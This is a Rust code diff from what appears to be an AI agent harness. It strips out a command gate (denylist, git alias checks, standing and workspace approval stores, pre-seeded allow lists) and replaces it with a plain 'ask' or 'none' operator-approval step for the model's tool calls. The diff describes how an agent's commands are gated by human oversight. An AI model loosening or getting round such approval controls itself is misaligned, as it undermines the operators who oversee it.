-            "--get-regexp",
-            r"^(gpg|pretty)\.|^format\.pretty$|^branch\.sort$",
-        ],
-    )?;
-    // Exit 1 is "no such key"; anything else but 0 is unread.
-    let keys = match keys.status.code() {
-        Some(0) => String::from_utf8_lossy(&keys.stdout).into_owned(),
-        Some(1) => String::new(),
-        _ => return None,
-    };
-    let signing = keys
-        .lines()
-        .any(|key| key != "format.pretty" && key != GIT_BRANCH_SORT);
-    let branch_sort = keys.lines().any(|key| key == GIT_BRANCH_SORT);
-    Some(Repository {
-        info_attributes,
-        signing,
-        branch_sort,
-    })
-}
-
-/// Reads one git alias, read-only, from the repository's and the user's
-/// config: `git config --get alias.<name>` in the worktree.
-pub type AliasReader = fn(&Path, &str) -> Option<String>;
-
-/// git's own reading of `alias.<name>` in `worktree`, with nothing but
-/// `PATH` and `HOME` passed: no repository hook runs for `git config`.
-#[must_use]
-pub fn git_alias(worktree: &Path, name: &str) -> Option<String> {
-    let output = git_reading(worktree, &["config", "--get", &format!("alias.{name}")])?;
-    if !output.status.success() {
-        return None;
-    }
-    let text = String::from_utf8(output.stdout).ok()?;
-    Some(text.trim_end_matches('\n').to_owned())
-}
-
-/// A `bash` call's command, judged: what the gate said once aliases are
-/// expanded and approvals applied, and what runs if it runs.
-#[derive(Debug, Clone)]
-pub struct Judged {
-    /// The command line, as the model sent it.
-    pub command: String,
-    /// The argv its line records: `bash -c <command>`.
-    pub argv: Vec<String>,
-    /// What runs: `argv`, or a free git read rewritten with its overrides.
-    pub run: Vec<String>,
-    /// Every segment's verdict.
-    pub judgement: Judgement,
-    /// Whether the line is a git alias, which no standing approval covers.
-    pub alias: bool,
-    /// For each segment, the allow-set entry that approved it.
-    pub covered_by: Vec<Option<usize>>,
-    digests: Digests,
-}
-
-impl Judged {
-    /// What the line comes to.
-    #[must_use]
-    pub fn outcome(&self) -> shell_gate::Outcome {
-        self.judgement.outcome()
-    }
-
-    /// The first prompting segment's `why`, as the log words it.
-    #[must_use]
-    pub fn why(&self) -> Option<&'static str> {
-        self.judgement
-            .segments
-            .iter()
-            .find_map(|segment| match &segment.verdict {
-                Verdict::Prompt(why) => Some(why_word(why)),
-                _ => None,
-            })
-    }
-
-    /// Whether a standing decision can answer the prompt: every prompting
-    /// segment has a shape, the line is no alias, and an `npm run` script
-    /// can be named.
-    #[must_use]
-    pub fn standing(&self) -> bool {
-        !self.alias
-            && self.judgement.segments.iter().all(|segment| {
-                !matches!(segment.verdict, Verdict::Prompt(_))
-                    || segment
-                        .shape
-                        .as_ref()
-                        .is_some_and(|shape| self.digests.wanted(shape).is_some())
-            })
-    }
-
-    /// The entries a standing decision of `scope` grants: one per prompting
-    /// segment's shape, and per digest it binds to.
-    #[must_use]
-    pub fn grants(&self, scope: Scope, decided_at: u64) -> Vec<Entry> {
-        let why = self.why().map(str::to_owned);
-        let mut out: Vec<Entry> = Vec::new();
-        for segment in &self.judgement.segments {
-            if !matches!(segment.verdict, Verdict::Prompt(_)) {
-                continue;
-            }
-            let Some(shape) = &segment.shape else {
-                continue;
-            };
-            for digest in self.digests.wanted(shape).unwrap_or_default() {
-                let entry = Entry {
-                    shape: shape.clone(),
-                    digest,
-                    scope,
-                    origin: Origin::Operator,
-                    decided_at: Some(decided_at),
-                    why: why.clone(),
-                    approved_unix_ms: None,
-                };
-                if !out
-                    .iter()
-                    .any(|e| e.shape == entry.shape && e.digest == entry.digest)
-                {
-                    out.push(entry);
-                }
-            }
-        }
-        out
-    }
-
-    /// Every prompting segment approved `once`, by a decision on this line.
-    pub fn approve_once(&mut self) {
-        let line = self.command.clone();
-        let once = Approval::Once { line: line.clone() };
-        for segment in &mut self.judgement.segments {
-            if matches!(segment.verdict, Verdict::Prompt(_)) && once.covers(&line, segment) {
-                segment.verdict = Verdict::Approved(Scope::Once);
-            }
-        }
-    }
-}
-
-/// The gate as the loop holds it: the denylist, the worktree an `npm`
-/// digest and a git alias are read in, and how an alias is read.
-#[derive(Debug, Clone)]
-pub struct Gate {
-    /// The list the drive judges by: [`Denylist::standard`].
-    pub denylist: Denylist,
-    /// The worktree, absolute.
-    pub worktree: PathBuf,
-    /// How a git alias is read.
-    pub aliases: AliasReader,
-    /// How the repository's state that a free read depends on is read.
-    pub repository: RepositoryReader,
-    /// Whether the session passes an `npm_config_*` variable: then no `npm`
-    /// command is standing.
-    pub npm_env: bool,
-}
-
-impl Gate {
-    /// The drive's gate over `worktree`, for a session passing
-    /// `environment` (the policy's names).
-    #[must_use]
-    pub fn standard(worktree: &Path) -> Self {
-        Self {
-            denylist: Denylist::standard(),
-            worktree: worktree.to_path_buf(),
-            aliases: git_alias,
-            repository: git_repository,
-            npm_env: false,
-        }
-    }
-
-    /// The same, knowing the environment a command is passed: an
-    /// `npm_config_*` name makes every `npm` command non-standing, since it
-    /// changes what npm runs as `.npmrc` does -- except
-    /// [`NPM_CONFIG_EXCUSED`].
-    #[must_use]
-    pub fn passing(mut self, environment: &[String]) -> Self {
-        self.npm_env = environment.iter().any(|name| {
-            let lower = name.to_ascii_lowercase();
-            CONFIG_PREFIXES
-                .iter()
-                .any(|prefix| lower.starts_with(prefix))
-                && !NPM_CONFIG_EXCUSED.contains(&name.as_str())
-        });
-        self
-    }
-
-    /// Whether the free read `words` (`git <sub> …`) can run as one in this
-    /// repository: its `info/attributes` is empty or absent, and, for a read
-    /// that prints commits -- `log`, `show`, and `git branch` verbose, with a
-    /// format, or under a configured `branch.sort` -- no `gpg.*`,
-    /// `format.pretty` or `pretty.*` key is in its effective config.
-    /// Unreadable is not free.
-    fn still_free(&self, words: &[String]) -> bool {
-        let Some(repository) = (self.repository)(&self.worktree) else {
-            return false;
-        };
-        let sub = words.get(1).map_or("", String::as_str);
-        let prints_commits = GIT_PRINTS_COMMITS.contains(&sub)
-            || (sub == "branch"
-                && (repository.branch_sort
-                    || words[2..].iter().any(|w| {
-                        GIT_BRANCH_VERBOSE.contains(&w.as_str()) || w.starts_with("--format")
-                    })));
-        let blocked = repository.info_attributes || (prints_commits && repository.signing);
-        !blocked
-    }
-
-    /// Judge `command` against `allowed`: the gate's verdict on the argv
-    /// it would run, a git alias read through to its expansion, a free read
-    /// kept free only where it can run with its overrides, and each
-    /// prompting segment approved where an entry covers it.
-    #[must_use]
-    pub fn judge(&self, command: &str, allowed: &[Entry]) -> Judged {
-        let argv = argv_of(command);
-        let mut judgement = shell_gate::judge_argv(&argv, &self.denylist);
-        let mut alias = false;
-        let mut run = argv.clone();
-        let simple = simple_git(command);
-        let mut free_words = simple.clone();
-        if let Some(words) = &simple
-            && let [only] = judgement.segments.as_slice()
-            && matches!(only.verdict, Verdict::Prompt(Why::Dynamic(_)))
-            && let Some(expanded) = (self.aliases)(&self.worktree, &words[1])
-        {
-            alias = true;
-            if let Some(shell_text) = expanded.strip_prefix('!') {
-                // A shell alias is dynamic, so it prompts -- but what it runs
-                // still meets the denylist, judged by its true shape.
-                let inner = shell_gate::judge_argv(&argv_of(shell_text), &self.denylist);
-                if inner.refused_by().is_some() {
-                    judgement = inner;
-                }
-                free_words = None;
-            } else if let Some(expansion) = alias_words(&expanded) {
-                let mut words_now = vec!["git".to_owned()];
-                words_now.extend(expansion);
-                words_now.extend(words[2..].iter().cloned());
-                judgement = shell_gate::judge_argv(&words_now, &self.denylist);
-                free_words = Some(words_now);
-            } else {
-                free_words = None;
-            }
-        }
-        let rewritable = free_words.as_ref().filter(
-            |_| matches!(judgement.segments.as_slice(), [only] if only.verdict == Verdict::Free),
-        );
-        let rewritable = rewritable.filter(|words| self.still_free(words));
-        if let Some(words) = rewritable {
-            run = free_read(words);
-        } else {
-            // A free read this cannot run with its overrides is not free.
-            for segment in &mut judgement.segments {
-                if segment.verdict == Verdict::Free && segment.shape.is_some() {
-                    segment.verdict = Verdict::Prompt(Why::NotApproved);
-                }
-            }
-        }
-        let digests = Digests::of(command, &judgement.segments, &self.worktree, self.npm_env);
-        let mut judged = Judged {
-            command: command.to_owned(),
-            argv,
-            run,
-            covered_by: vec![None; judgement.segments.len()],
-            judgement,
-            alias,
-            digests,
-        };
-        if !alias {
-            cover(&mut judged, allowed);
-        }
-        judged
-    }
-}
-
-/// Each prompting segment of `judged` an entry of `allowed` covers, approved
-/// under that entry's scope: its shape by the gate's own `covers`, and its
-/// digests, where it binds any, every one held by an entry of that shape.
-fn cover(judged: &mut Judged, allowed: &[Entry]) {
-    let line = judged.command.clone();
-    for (at, segment) in judged.judgement.segments.iter_mut().enumerate() {
-        if !matches!(segment.verdict, Verdict::Prompt(_)) {
-            continue;
-        }
-        let Some(shape) = segment.shape.clone() else {
-            continue;
-        };
-        let Some(wanted) = judged.digests.wanted(&shape) else {
-            continue;
-        };
-        let covering = |entry: &Entry| {
-            Approval::Standing {
-                scope: entry.scope,
-                shape: entry.shape.clone(),
-            }
-            .covers(&line, segment)
-        };
-        let all_held = wanted.iter().all(|digest| {
-            allowed
-                .iter()
-                .any(|entry| covering(entry) && entry.digest == *digest)
-        });
-        if !all_held {
-            continue;
-        }
-        let Some(first) = allowed
-            .iter()
-            .position(|entry| covering(entry) && wanted.contains(&entry.digest))
-        else {
-            continue;
-        };
-        segment.verdict = Verdict::Approved(allowed[first].scope);
-        judged.covered_by[at] = Some(first);
-    }
-}
-
-/// The words of `command` when it is one plain git call -- one simple
-/// command, no assignment or redirection, every word literal, `git` then a
-/// subcommand with no option before it -- which a free read can be run as
-/// directly, and an alias read through.
-fn simple_git(command: &str) -> Option<Vec<String>> {
-    let list = shell::parse(command).ok()?;
-    let [and_or] = list.items.as_slice() else {
-        return None;
-    };
-    let [link] = and_or.chain.as_slice() else {
-        return None;
-    };
-    let [shell::Command::Simple(simple)] = link.pipeline.as_slice() else {
-        return None;
-    };
-    if and_or.background
-        || !simple.assignments.is_empty()
-        || !simple.redirections.is_empty()
-        || simple.words.iter().any(|w| !w.literal)
-    {
-        return None;
-    }
-    let words: Vec<String> = simple.words.iter().map(|w| w.text.clone()).collect();
-    (words.first().map(String::as_str) == Some("git")
-        && words.get(1).is_some_and(|sub| !sub.starts_with('-')))
-    .then_some(words)
-}
-
-/// An alias's value as words, when it is literal words alone.
-fn alias_words(value: &str) -> Option<Vec<String>> {
-    let list = shell::parse(value).ok()?;
-    let [and_or] = list.items.as_slice() else {
-        return None;
-    };
-    let [link] = and_or.chain.as_slice() else {
-        return None;
-    };
-    let [shell::Command::Simple(simple)] = link.pipeline.as_slice() else {
-        return None;
-    };
-    if !simple.assignments.is_empty()
-        || !simple.redirections.is_empty()
-        || simple.words.is_empty()
-        || simple.words.iter().any(|w| !w.literal)
-    {
-        return None;
-    }
-    Some(simple.words.iter().map(|w| w.text.clone()).collect())
-}
-
-/// A free git read as it runs: `git`, git's programs off, the subcommand,
-/// the diff programs and submodules off where it takes them, then the
-/// model's arguments.
-fn free_read(words: &[String]) -> Vec<String> {
-    let mut run = vec!["env".to_owned()];
-    run.extend(GIT_FREE_ENV.iter().map(|w| (*w).to_owned()));
-    run.push("git".to_owned());
-    run.extend(GIT_FREE_CONFIG.iter().map(|w| (*w).to_owned()));
-    run.push(words[1].clone());
-    if GIT_DIFFING.contains(&words[1].as_str()) {
-        run.extend(GIT_NO_PROGRAMS.iter().map(|w| (*w).to_owned()));
-    }
-    if GIT_SUBMODULE_READS.contains(&words[1].as_str()) {
-        run.push(GIT_NO_SUBMODULES.to_owned());
-    }
-    run.extend(words[2..].iter().cloned());
-    run
-}
-
 /// What a refused call shows the model, in the ordinary register: `detail` is
-/// the denylist's entry, or the call's arguments.
+/// the call's arguments.
 #[must_use]
 pub fn refusal_text(reason: log::ToolRefusal, detail: &str) -> String {
     match reason {
-        log::ToolRefusal::Denylist => format!(
-            "(the drive did not run this command: `{detail}` is on the drive's denylist, which \
-             no approval grants.)\n"
-        ),
         log::ToolRefusal::Declined => {
-            "(the drive did not run this command: the user declined it.)\n".to_owned()
+            "(the drive did not run this call: the user declined it.)\n".to_owned()
         }
         // With the parser's own error: the model finds its call in the
         // conversation as what could be read of it, which looks right.
@@ -1730,18 +620,13 @@ pub fn cwd_label(worktree: &Path, home: Option<&Path>) -> String {
 }
 
 /// What a regimen declares for the loop.
-// Each flag is one of the regimen's own on-or-off switches, as it wrote it.
-#[allow(clippy::struct_excessive_bools)]
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct Declared {
-    /// The pre-seeded session allow set, as written.
-    pub allowed_commands: Vec<String>,
     /// `[limits] max_steps`.
     pub max_steps: Option<u32>,
-    /// The stance, as written.
-    pub approval_policy: Option<String>,
-    /// `approval = "none"`: no gate decision, no prompt.
-    pub approvals_off: bool,
+    /// `approval = "ask"`: the operator is asked before the model does
+    /// something.
+    pub asks: bool,
     /// `tool_call_text_fallback = "on"`: a call written as text is
     /// recovered when a turn makes no native call (#560).
     pub text_fallback: bool,
@@ -1863,14 +748,24 @@ pub fn output_cap(regimen: &Regimen) -> Result<OutputCap, String> {
     })
 }
 
+/// Whether a session asks, as [`APPROVAL`] and `serve --approval` say it:
+/// `"ask"`, or `"none"`. `None` for any other word.
+#[must_use]
+pub fn asks(word: &str) -> Option<bool> {
+    match word {
+        "ask" => Some(true),
+        "none" => Some(false),
+        _ => None,
+    }
+}
+
 /// What `regimen` declares for the loop, or `None` when it runs no commands
-/// (no [`ALLOWED_COMMANDS`]).
+/// (no [`APPROVAL`]).
 ///
 /// # Errors
 ///
-/// A key of the wrong shape: `allowed_commands` not a list of non-empty
-/// strings, `max_steps` not a positive integer, `approval_policy` not a
-/// string.
+/// A key of the wrong shape: `approval` neither of its two words, or
+/// `max_steps` not a positive integer.
 pub fn declared(regimen: &Regimen) -> Result<Option<Declared>, String> {
     let output_cap = output_cap(regimen)?;
     let surface = tool_surface(regimen)?;
@@ -1891,20 +786,10 @@ pub fn declared(regimen: &Regimen) -> Result<Option<Declared>, String> {
     };
     // The top-level key (#569), leniently, before `[limits]`.
     let max_steps = crate::drive::regimen::top_level_max_steps(regimen).or(in_limits);
-    let approval_policy = match regimen.get(APPROVAL_POLICY) {
+    let asks = match regimen.get(APPROVAL) {
         None => None,
-        Some(regimen::Value::String(text)) => Some(text.clone()),
-        Some(_) => return Err(format!("`{APPROVAL_POLICY}` is not a string")),
-    };
-    let approvals_off = match regimen.get(APPROVAL) {
-        None => false,
-        Some(regimen::Value::String(state)) if state == "none" => true,
-        Some(_) => {
-            return Err(format!(
-                "`{APPROVAL}` takes one value, \"none\" (approvals off); leave it out for the \
-                 gate"
-            ));
-        }
+        Some(regimen::Value::String(word)) if asks(word).is_some() => asks(word),
+        Some(_) => return Err(format!("`{APPROVAL}` is \"ask\" or \"none\"")),
     };
     let text_fallback = match regimen.get(TOOL_CALL_TEXT_FALLBACK) {
         None => false,
@@ -1918,39 +803,9 @@ pub fn declared(regimen: &Regimen) -> Result<Option<Declared>, String> {
     };
     // A call hook's lever with a value it does not take is refused at start.
     super::call_hook::check(regimen)?;
-    let Some(value) = regimen.get(ALLOWED_COMMANDS) else {
-        // Approvals off runs commands with no allow set to seed.
-        return Ok(approvals_off.then(|| Declared {
-            allowed_commands: Vec::new(),
-            max_steps,
-            approval_policy,
-            approvals_off,
-            text_fallback,
-            output_cap,
-            surface,
-            background: true,
-            timeout_ms: bash_timeout_ms(regimen),
-        }));
-    };
-    let regimen::Value::Array(items) = value else {
-        return Err(format!("`{ALLOWED_COMMANDS}` is not a list"));
-    };
-    let mut allowed_commands = Vec::with_capacity(items.len());
-    for item in items {
-        match item {
-            regimen::Value::String(text) if !text.is_empty() => allowed_commands.push(text.clone()),
-            _ => {
-                return Err(format!(
-                    "`{ALLOWED_COMMANDS}` holds something that is not a non-empty string"
-                ));
-            }
-        }
-    }
-    Ok(Some(Declared {
-        allowed_commands,
+    Ok(asks.map(|asks| Declared {
         max_steps,
-        approval_policy,
-        approvals_off,
+        asks,
         text_fallback,
         output_cap,
         surface,
@@ -1959,62 +814,8 @@ pub fn declared(regimen: &Regimen) -> Result<Option<Declared>, String> {
     }))
 }
 
-/// The pre-seeded entries `commands` declare: each line's segments, by shape
-/// (#29 5981447912: the allow set is a receipt, and `allowed_commands` is a
-/// pre-seeded session set).
-///
-/// # Errors
-///
-/// A line the denylist refuses, or one with a segment no standing approval
-/// could cover.
-pub fn preseeded(commands: &[String], gate: &Gate) -> Result<Vec<Entry>, String> {
-    let mut out: Vec<Entry> = Vec::new();
-    for command in commands {
-        let judged = shell_gate::judge_argv(&argv_of(command), &gate.denylist);
-        if let Some(entry) = judged.refused_by() {
-            return Err(format!(
-                "`{ALLOWED_COMMANDS}` names `{command}`, which the denylist refuses (`{entry}`)"
-            ));
-        }
-        let digests = Digests::of(command, &judged.segments, &gate.worktree, gate.npm_env);
-        for segment in &judged.segments {
-            let Some(shape) = &segment.shape else {
-                return Err(format!(
-                    "`{ALLOWED_COMMANDS}` names `{command}`, which no standing approval can \
-                     cover (a segment with no shape)"
-                ));
-            };
-            let Some(wanted) = digests.wanted(shape) else {
-                return Err(format!(
-                    "`{ALLOWED_COMMANDS}` names `{command}`, whose `npm run` script cannot be named"
-                ));
-            };
-            for digest in wanted {
-                if !out.iter().any(|e| e.shape == *shape && e.digest == digest) {
-                    out.push(Entry {
-                        shape: shape.clone(),
-                        digest,
-                        scope: Scope::Preseeded,
-                        origin: Origin::Regimen,
-                        decided_at: None,
-                        why: None,
-                        approved_unix_ms: None,
-                    });
-                }
-            }
-        }
-    }
-    Ok(out)
-}
-
-/// The workspace approvals of one worktree, kept outside it (#298 point 7).
-#[derive(Debug, Clone, PartialEq, Eq)]
-pub struct Store {
-    path: PathBuf,
-}
-
-/// The state directory the drive keeps its approvals under:
-/// `$XDG_STATE_HOME`, else `$HOME/.local/state`.
+/// Where the drive keeps what outlives a session: `$XDG_STATE_HOME`, else
+/// `$HOME/.local/state`.
 #[must_use]
 pub fn state_home() -> Option<PathBuf> {
     std::env::var_os("XDG_STATE_HOME")
@@ -2027,157 +828,14 @@ pub fn state_home() -> Option<PathBuf> {
         })
 }
 
-impl Store {
-    /// Where `worktree`'s approvals are kept under `state_home`:
-    /// `discipline/approvals/<sha256 of the canonical worktree path>.toml`.
-    #[must_use]
-    pub fn path_for(state_home: &Path, worktree: &Path) -> PathBuf {
-        let canonical = crate::isolation::policy::canonical_prefix(worktree);
-        state_home
-            .join("discipline")
-            .join("approvals")
-            .join(format!(
-                "{}.toml",
-                sha256_hex(canonical.to_string_lossy().as_bytes())
-            ))
-    }
-
-    /// The store for `worktree`, and the approvals it already holds.
-    ///
-    /// # Errors
-    ///
-    /// The store would lie in the worktree or a directory `policy` declares
-    /// writable, where a command could write an approval; or it holds text
-    /// that is not a store.
-    pub fn open(
-        state_home: &Path,
-        worktree: &Path,
-        policy: &Policy,
-    ) -> Result<(Self, Vec<Entry>), String> {
-        let path = Self::path_for(state_home, worktree);
-        let resolved = crate::isolation::policy::canonical_prefix(&path);
-        let writable = std::iter::once(crate::isolation::policy::canonical_prefix(worktree)).chain(
-            policy
-                .writable
-                .iter()
-                .map(|dir| crate::isolation::policy::resolved(dir)),
-        );
-        for dir in writable {
-            if resolved.starts_with(&dir) {
-                return Err(format!(
-                    "the approvals store `{}` lies in `{}`, which a command can write; refusing \
-                     to start",
-                    path.display(),
-                    dir.display()
-                ));
-            }
-        }
-        let entries = match std::fs::read_to_string(&path) {
-            Ok(text) => read_store(&text).map_err(|why| format!("{}: {why}", path.display()))?,
-            Err(why) if why.kind() == std::io::ErrorKind::NotFound => Vec::new(),
-            Err(why) => return Err(format!("{} cannot be read: {why}", path.display())),
-        };
-        Ok((Self { path }, entries))
-    }
-
-    /// Where it is.
-    #[must_use]
-    pub fn path(&self) -> &Path {
-        &self.path
-    }
-
-    /// Write `entries`, the worktree's workspace approvals, whole: each
-    /// kept with the time it was approved, or `now` where it carries none.
-    ///
-    /// # Errors
-    ///
-    /// The file could not be written, or an entry holds a character the
-    /// store cannot spell.
-    pub fn write(&self, entries: &[Entry], now: u64) -> Result<(), String> {
-        let mut text = String::from(
-            "# discipline's workspace approvals for one worktree (#298 point 7), written by\n\
-             # diet-drive. Each table is one approval: its shape, the digest it binds to,\n\
-             # its scope, why it prompted and when it was approved.\n",
-        );
-        for (at, entry) in entries.iter().enumerate() {
-            let fields = [
-                Some(("program", entry.shape.program.as_str())),
-                entry.shape.subcommand.as_deref().map(|s| ("subcommand", s)),
-                entry.digest.as_deref().map(|d| ("digest", d)),
-                Some(("scope", "workspace")),
-                entry.why.as_deref().map(|w| ("why", w)),
-            ];
-            let _ = write!(text, "\n[approval-{}]\n", at + 1);
-            for (key, value) in fields.into_iter().flatten() {
-                if value
-                    .chars()
-                    .any(|c| c == '"' || c == '\\' || c.is_control())
-                {
-                    return Err(format!(
-                        "the approval of `{}` holds a character the store cannot spell",
-                        entry.shape
-                    ));
-                }
-                let _ = writeln!(text, "{key} = \"{value}\"");
-            }
-            let approved = entry.approved_unix_ms.unwrap_or(now);
-            let _ = writeln!(text, "approved_unix_ms = {approved}");
-        }
-        if let Some(dir) = self.path.parent() {
-            std::fs::create_dir_all(dir)
-                .map_err(|why| format!("{} cannot be made: {why}", dir.display()))?;
-        }
-        std::fs::write(&self.path, text)
-            .map_err(|why| format!("{} cannot be written: {why}", self.path.display()))
-    }
-}
-
-/// The entries a store's text holds.
-fn read_store(text: &str) -> Result<Vec<Entry>, String> {
-    let read = regimen::parse(text).map_err(|why| format!("not a store: {why:?}"))?;
-    let mut out = Vec::new();
-    for (_, table) in read.iter() {
-        let regimen::Value::Table(fields) = table else {
-            return Err("a key outside an approval's table".to_owned());
-        };
-        let text = |key: &str| match fields.get(key) {
-            Some(regimen::Value::String(value)) => Some(value.clone()),
-            _ => None,
-        };
-        let program = text("program").ok_or("an approval with no program")?;
-        out.push(Entry {
-            shape: Shape {
-                program,
-                subcommand: text("subcommand"),
-            },
-            digest: text("digest"),
-            scope: Scope::Workspace,
-            origin: Origin::Store,
-            // Decided before this session opened: the earliest moment on
-            // its clock.
-            decided_at: Some(0),
-            why: text("why").or_else(|| Some("not_approved".to_owned())),
-            approved_unix_ms: match fields.get("approved_unix_ms") {
-                Some(regimen::Value::Integer(ms)) => u64::try_from(*ms).ok(),
-                _ => None,
-            },
-        });
-    }
-    Ok(out)
-}
-
-/// The decisions an operator made, by scope, and the calls declined.
+/// How the operator answered the questions before a call.
 #[derive(Debug, Clone, Copy, Default, PartialEq, Eq)]
 pub struct Counts {
-    /// `once` decisions.
+    /// Yes, to one call.
     pub once: u64,
-    /// `session` decisions.
+    /// Yes, to everything until the session ends.
     pub session: u64,
-    /// `workspace` decisions.
-    pub workspace: u64,
-    /// Pre-seeded entries.
-    pub preseeded: u64,
-    /// Prompts declined.
+    /// No.
     pub declined: u64,
 }
 
@@ -2281,7 +939,7 @@ pub(crate) fn porcelain(repo: &Path) -> String {
         }
     }
     command
-        .args(GIT_FREE_CONFIG)
+        .args(GIT_CONFIG)
         .args(["status", "--porcelain"])
         .current_dir(repo);
     match crate::isolation::said_by(&mut command) {
@@ -2366,52 +1024,22 @@ pub fn reference_modified(policy: &Policy, baseline: &Baseline) -> BTreeMap<Stri
     out
 }
 
-/// The session's receipt (#298 point 9; #29 5981447912): the final allow
-/// set with each entry's scope and origin, the denylist's digest, the
-/// decisions by scope, the regimen's stance, what dependencies' lifecycle
-/// scripts were, the environment a command received, and what became of
-/// each writable reference checkout.
+/// The session's receipt (#298 point 9): how the operator answered the
+/// questions before a call, the environment a command received, and what
+/// became of each writable reference checkout.
 #[must_use]
-pub fn receipt(
-    allowed: &[Entry],
-    counts: Counts,
-    approval_policy: Option<&str>,
-    policy: &Policy,
-    reference: &BTreeMap<String, String>,
-) -> Value {
+pub fn receipt(counts: Counts, policy: &Policy, reference: &BTreeMap<String, String>) -> Value {
     let text = |s: &str| Value::String(s.to_owned());
     let count = |n: u64| Value::Integer(i64::try_from(n).unwrap_or(i64::MAX));
-    let allow = allowed
-        .iter()
-        .map(|entry| {
-            let mut fields = BTreeMap::from([
-                ("shape".to_owned(), text(&entry.shape.to_string())),
-                ("scope".to_owned(), text(scope_tag(entry.scope).tag())),
-                ("origin".to_owned(), text(entry.origin.tag())),
-            ]);
-            if let Some(digest) = &entry.digest {
-                fields.insert("digest".to_owned(), text(digest));
-            }
-            Value::Object(fields)
-        })
-        .collect();
     let mut fields = BTreeMap::from([
-        ("allow".to_owned(), Value::Array(allow)),
-        (
-            "denylist_sha256".to_owned(),
-            text(&shell_gate::denylist_digest()),
-        ),
         (
             "approvals".to_owned(),
             Value::Object(BTreeMap::from([
                 ("once".to_owned(), count(counts.once)),
                 ("session".to_owned(), count(counts.session)),
-                ("workspace".to_owned(), count(counts.workspace)),
-                ("preseeded".to_owned(), count(counts.preseeded)),
                 ("declined".to_owned(), count(counts.declined)),
             ])),
         ),
-        ("lifecycle_scripts".to_owned(), text(LIFECYCLE_SCRIPTS)),
         (
             "env_passthrough".to_owned(),
             Value::Array(policy.environment.iter().map(|name| text(name)).collect()),
@@ -2426,9 +1054,6 @@ pub fn receipt(
             ),
         ),
     ]);
-    if let Some(stance) = approval_policy {
-        fields.insert(APPROVAL_POLICY.to_owned(), text(stance));
-    }
     // The Unix sockets its commands could connect to.
     if !policy.unix_sockets.is_empty() {
         fields.insert(
@@ -2477,19 +1102,9 @@ pub struct Tools {
     pub cwd: String,
     /// The step bound: the `max_steps`-th request's calls do not run.
     pub max_steps: Option<u32>,
-    /// Who answers a prompt.
-    pub decider: Decider,
-    /// The gate.
-    pub gate: Gate,
-    /// The allow set the session opens with: pre-seeds, then the store's.
-    pub allowed: Vec<Entry>,
-    /// The workspace store, when the session keeps one.
-    pub store: Option<Store>,
-    /// The regimen's stance, for the receipt.
-    pub approval_policy: Option<String>,
-    /// Approvals off (`approval = "none"`): every command runs with no gate
-    /// decision and no prompt, under the same confinement.
-    pub approvals_off: bool,
+    /// Who is asked before the model does something, in a session that asks
+    /// (`approval = "ask"`); `None` in one that asks before nothing.
+    pub asks: Option<Decider>,
     /// Whether a call the model writes as text is recovered when a turn
     /// makes no native call (#560).
     pub text_fallback: bool,
@@ -2517,9 +1132,9 @@ pub struct Tools {
 }
 
 vocabulary! {
-    /// Who answers a prompt.
+    /// Who answers the questions of a session that asks.
     Decider {
-        /// Nobody: every prompt is declined (the gym, #298 point 9).
+        /// Nobody, so each answer is a no (the gym, #298 point 9).
         Decline => "decline",
         /// An operator, through `serve`'s `POST /approve` (point 8). The loop
         /// waits, with no timeout.
@@ -2528,48 +1143,51 @@ vocabulary! {
 }
 
 vocabulary! {
-    /// An operator's answer to a prompt.
+    /// An operator's answer to a question.
     Decision {
-        /// Run it, this once.
+        /// Yes, this once.
         Once => "once",
-        /// Run it, and every call of its shapes this session.
+        /// Yes, to this and to everything that comes, whatever it is, until
+        /// the session ends.
         Session => "session",
-        /// Run it, and every call of its shapes in this worktree, kept.
-        Workspace => "workspace",
-        /// Do not run it.
+        /// No.
         Decline => "decline",
     }
 }
 
-/// A prompt waiting on the operator: what `/events` shows as `event:
-/// waiting` (#298 point 8), in the shape #389 ruled at 5982826097 point 2
-/// and #400's surface reads.
+/// A question that waits on the operator before a call is made: what
+/// `/events` shows as `event: waiting` (#298 point 8), and what `GET /state`
+/// has as its `approval` (#756). It has the call's tool and arguments, and
+/// what a person needs to know beside them, so that whoever puts it to them
+/// needs nothing else.
 #[derive(Debug, Clone, PartialEq, Eq)]
 pub struct Prompt {
     /// The request whose response carried the call.
     pub request: u64,
-    /// The turn.
-    pub turn: u32,
-    /// The call's id, as the model streamed it: what `POST /approve` names.
+    /// The call's id: what `POST /approve` names.
     pub id: String,
-    /// The command line.
-    pub command: String,
-    /// Where it would run, as its line records it.
-    pub cwd: String,
-    /// The gate's reading, segment by segment: `text`, `program` and
-    /// `subcommand` (its shape, when it has one), `verdict`, and `why` on a
-    /// prompting segment only.
-    pub segments: Value,
-    /// Why it prompted: the first prompting segment's word.
-    pub reason: String,
-    /// Whether `session` or `workspace` can answer it. Not on the wire.
-    pub standing: bool,
+    /// The tool's name.
+    pub name: String,
+    /// The arguments, as the model wrote them.
+    pub arguments: String,
+    /// What is said beside them.
+    pub about: About,
+}
+
+/// What a question says of a call beside its tool and its arguments.
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum About {
+    /// Of a command, a `write` or an `edit`: the folder that it runs in, as a
+    /// command's line records it, and the file that a `write` would replace,
+    /// where there is one.
+    Here(String, Option<Replaced>),
+    /// Of a tool of an MCP server: the server's name, and what the server
+    /// calls the tool for a person.
+    Tool(String, String),
 }
 
 impl Prompt {
-    /// The prompt as one line of JSON: the `waiting` event's data, the keys
-    /// ruled at #389 5982826097 and no others -- `request`, `id`,
-    /// `command`, `cwd`, `reason`, `segments`.
+    /// The question as one line of JSON: the `waiting` event's data.
     #[must_use]
     pub fn render(&self) -> String {
         let mut out = String::new();
@@ -2577,116 +1195,51 @@ impl Prompt {
         out
     }
 
-    /// The same keys as a value: what `GET /state` names as its `approval`
-    /// (#756).
+    /// The same as a value. It has the `request`, `id`, `name` and `arguments`
+    /// that the call's `tool_call` line will have, and beside them:
+    ///
+    /// - of a command, a `write` and an `edit`, the `cwd`;
+    /// - of a `write` over a file that is there, `replaces`, an object with that
+    ///   file's `text`, or an empty one where the text cannot be shown;
+    /// - of a tool of an MCP server, the `server` and the tool's `title`.
     #[must_use]
     pub fn value(&self) -> Value {
         let text = |s: &str| Value::String(s.to_owned());
-        Value::Object(BTreeMap::from([
-            (
-                "request".to_owned(),
-                Value::Integer(i64::try_from(self.request).unwrap_or(i64::MAX)),
-            ),
-            ("id".to_owned(), text(&self.id)),
-            ("command".to_owned(), text(&self.command)),
-            ("cwd".to_owned(), text(&self.cwd)),
-            ("reason".to_owned(), text(&self.reason)),
